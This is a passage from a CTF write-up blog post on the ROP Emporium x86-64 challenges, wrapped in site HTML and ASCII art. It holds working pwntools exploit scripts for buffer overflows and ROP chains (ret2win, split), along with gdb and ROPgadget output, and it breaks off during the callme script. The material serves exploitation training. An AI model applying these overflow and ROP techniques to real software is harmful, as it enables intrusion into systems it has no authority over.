+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="corner-art corner-art-bl" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="page-frame">
+                    <div class="site-shell" id="site-shell">
+
+        <header class="masthead">
+            <div class="masthead-inner">
+                <div class="masthead-top">
+                    <div>
+                        <div class="site-banner">=:[ ACHILLAMAN.GITHUB.IO ]:=</div>
+                        <div class="site-subbanner">PWN / REVERSE ENGINEERING / RESEARCH / NOTES</div>
+                    </div>
+                    <div class="masthead-controls">
+                        <button class="icon-btn" id="sidebar-toggle" aria-label="Toggle navigation" aria-expanded="true" type="button">[ NAV ]</button>
+                        <label class="theme-picker" for="theme-select">
+                            <span class="theme-picker-label">THEME</span>
+                            <select class="theme-select" id="theme-select" aria-label="Theme">
+                                <option value="night">NIGHT</option>
+                                <option value="dark">DARK</option>
+                                <option value="white">WHITE</option>
+                            </select>
+                        </label>
+                    </div>
+                </div>
+                <div class="masthead-rule">--------------------------------------------------------------------------------</div>
+            </div>
+        </header>
+
+        <div class="layout">
+<aside class="sidebar" id="sidebar" aria-label="Site navigation">
+                <div class="sidebar-block">
+                    <div class="sidebar-title">.:: NAVIGATION ::.</div>
+                    <nav class="site-nav" aria-label="Primary">
+                        <ul class="nav-list">
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/" class="nav-link nav-link-primary ">[1] Introduction</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/" class="nav-link ">+ Whoami</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/writeups/" class="nav-link nav-link-primary ">[2] Writeups & Archive</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/writeups/" class="nav-link ">+ Notable CTF Writeups</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/archive/" class="nav-link ">+ Full CTF Archive</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/research/" class="nav-link ">+ Research</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            
+                        </ul>
+                    </nav>
+                </div>
+
+<div class="sidebar-block">
+                    <div class="sidebar-title">.:: CONTACT ::.</div>
+                    <div class="sidebar-text">
+                        <div>github: <a class="sidebar-foot-link" href="https://github.com/AchillaMan" target="_blank" rel="noopener noreferrer">AchillaMan</a></div>
+                        <div>discord: achillaman</div>
+                    </div>
+                </div>
+            </aside>
+
+            <main class="page-content">
+                <div class="page-inner">
+                    
+                    <header class="post-header">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="post-kicker">
+                            <span>Category: pwn</span>
+                            <span>Date: 2026-09-09</span>
+                        </div>
+                        <h1 class="post-title">ROP emporium</h1>
+                        
+                        <div class="tags post-tags">
+                            <span class="tag">[x86-64]</span><span class="tag">[rop]</span>
+                        </div>
+                        
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                    </header>
+                    
+
+                    <article class="prose">
+                        <ul id="markdown-toc">
+  <li><a href="#ret2win" id="markdown-toc-ret2win">ret2win</a></li>
+  <li><a href="#split" id="markdown-toc-split">split</a></li>
+  <li><a href="#callme" id="markdown-toc-callme">callme</a></li>
+  <li><a href="#write4" id="markdown-toc-write4">write4</a></li>
+  <li><a href="#badchars" id="markdown-toc-badchars">badchars</a></li>
+  <li><a href="#fluff" id="markdown-toc-fluff">fluff</a></li>
+  <li><a href="#pivot" id="markdown-toc-pivot">pivot</a></li>
+  <li><a href="#ret2csu" id="markdown-toc-ret2csu">ret2csu</a></li>
+</ul>
+
+<h2 id="ret2win">ret2win</h2>
+<p>basic ret2win challenge, no mitigations
+our input length is not properly checked, which results
+to a return address overwrite to point to win()</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="n">p</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="sh">'</span><span class="s">./ret2win</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span><span class="o">*</span><span class="mi">40</span> <span class="o">+</span> <span class="nf">p64</span><span class="p">(</span><span class="mh">0x400756</span><span class="p">)</span>
+<span class="n">p</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">)</span>
+<span class="n">p</span><span class="p">.</span><span class="nf">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+
+<span class="n">p</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="split">split</h2>
+<p>in this challenge one thing changes</p>
+<ol>
+  <li>there is no win() function</li>
+</ol>
+
+<p>however, according to the challenge description there is a ready to use <code class="language-plaintext highlighter-rouge">'/bin/cat flag.txt'</code>.
+paired with a <code class="language-plaintext highlighter-rouge">system()</code> call and a <code class="language-plaintext highlighter-rouge">pop rdi; ret</code> gadget, a pop rdi gadget basically loads
+anything we want in the rdi register which according to the x86_x64 calling convention is the first
+argument of any function, so what we want to do with the info we are given is to call <code class="language-plaintext highlighter-rouge">system('/bin/cat flag.txt')</code>,</p>
+
+<p>we had to find the addresses for the pop rdi gadget, the system call and the string we need to use through gdb,
+thankfully there are intentionally placed functions and strings in the binary which give us these for free:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; disas usefulFunction
+Dump of assembler code for function usefulFunction:
+   0x0000000000400742 &lt;+0&gt;:     push   rbp
+   0x0000000000400743 &lt;+1&gt;:     mov    rbp,rsp
+   0x0000000000400746 &lt;+4&gt;:     mov    edi,0x40084a
+   0x000000000040074b &lt;+9&gt;:     call   0x400560 &lt;system@plt&gt;
+   0x0000000000400750 &lt;+14&gt;:    nop
+   0x0000000000400751 &lt;+15&gt;:    pop    rbp
+   0x0000000000400752 &lt;+16&gt;:    ret
+</code></pre></div></div>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/gs &amp;usefulString
+0x601060 &lt;usefulString&gt;:        "/bin/cat flag.txt"
+</code></pre></div></div>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>$ ROPgadget --binary split --only "pop|ret"
+Gadgets information
+============================================================
+0x00000000004007bc : pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
+0x00000000004007be : pop r13 ; pop r14 ; pop r15 ; ret
+0x00000000004007c0 : pop r14 ; pop r15 ; ret
+0x00000000004007c2 : pop r15 ; ret
+0x00000000004007bb : pop rbp ; pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
+0x00000000004007bf : pop rbp ; pop r14 ; pop r15 ; ret
+0x0000000000400618 : pop rbp ; ret
+0x00000000004007c3 : pop rdi ; ret &lt;------ this is the gadget we want
+0x00000000004007c1 : pop rsi ; pop r15 ; ret
+0x00000000004007bd : pop rsp ; pop r13 ; pop r14 ; pop r15 ; ret
+0x000000000040053e : ret
+0x0000000000400542 : ret 0x200a
+
+Unique gadgets found: 12
+</code></pre></div></div>
+
+<p>we finally construct the solve script using these addresses:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./split</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">call_system</span> <span class="o">=</span> <span class="mh">0x40074b</span>
+<span class="n">cat_flag</span> <span class="o">=</span> <span class="mh">0x601060</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">(</span>
+	<span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
+	<span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">),</span>
+	<span class="nf">p64</span><span class="p">(</span><span class="n">cat_flag</span><span class="p">),</span>
+	<span class="nf">p64</span><span class="p">(</span><span class="n">call_system</span><span class="p">)</span>
+<span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="callme">callme</h2>
+<p>this challenge tasks us with calling 3 different plt function entries with 3 arguments</p>
+
+<ul>
+  <li>the plt (procedure linkage table) is a mechanism which links our executable code with external libraries’ code, because of aslr, external libraries are always loaded into random memory addresses, the plt uses predictable addresses to call those external functions so the compiler doesn`t need to guess the addresses, the good thing about the plt is that in the end we don’t need to guess them to write our exploit neither (except if PIE is enabled, but it doesn’t matter for this challenge as it is turned off)</li>
+</ul>
+
+<p>we are asked to call <code class="language-plaintext highlighter-rouge">callme_one(0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)</code>, <code class="language-plaintext highlighter-rouge">callme_two(0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)</code>, <code class="language-plaintext highlighter-rouge">callme_three(0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)</code></p>
+
+<p>since we don’t know the actual addresses of these functions in the external library we leverage the plt which uses fixed addresses (no PIE), we also apply the same concept from the previous challenge except we have to
+use three arguments, in the x86_64 calling convention the first 3 arguments of a function are in this order rdi, rsi, rdx, with rdi being the first argument and rdx being the 3rd, we construct the final solve script based
+on these principles:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./callme</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">40</span>
+
